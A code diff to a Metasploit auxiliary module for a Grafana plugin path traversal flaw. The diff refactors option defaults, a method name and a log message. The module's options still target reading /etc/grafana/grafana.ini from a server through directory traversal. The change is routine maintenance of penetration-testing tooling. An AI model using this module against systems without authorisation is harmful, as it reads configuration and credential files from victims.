@@ -11,6 +11,9 @@ class MetasploitModule < Msf::Auxiliary
     super(
       update_info(
         info,
+        'DefaultOptions' => {
+          'RPORT' => 3000
+        },
         'Name' => 'Grafana Plugin Path Traversal',
         'Description' => %q{
           Grafana versions 8.0.0-beta1 through 8.3.0 prior to 8.0.7, 8.1.8, 8.2.7, or 8.3.1 are vulnerable to directory traversal
@@ -40,7 +43,6 @@ class MetasploitModule < Msf::Auxiliary
     )
     register_options(
       [
-        Opt::RPORT(3000),
         OptString.new('TARGETURI', [ true, 'Path to Grafana instance', '/']),
         OptString.new('FILEPATH', [true, 'The name of the file to download', '/etc/grafana/grafana.ini']),
         OptInt.new('DEPTH', [true, 'Traversal depth', 13]),
@@ -56,7 +58,7 @@ class MetasploitModule < Msf::Auxiliary
     print_status("#{host} - Progress #{current.to_s.rjust(Math.log10(total).ceil + 1)}/#{total} (#{((current.to_f / total) * 100).truncate(2)}%)")
   end
 
-  def check
+  def check_host(_ip)
     res = send_request_cgi!({
       'method' => 'GET',
       'uri' => normalize_uri(target_uri.path)
@@ -116,7 +118,7 @@ class MetasploitModule < Msf::Auxiliary
         res.body,
         File.basename(datastore['FILEPATH'])
       )
-      print_good("#{Rex::Socket.to_authority(rhost, rport)} - File saved in: #{path}")
+      print_good("File saved in: #{path}")
       break
     end
   end
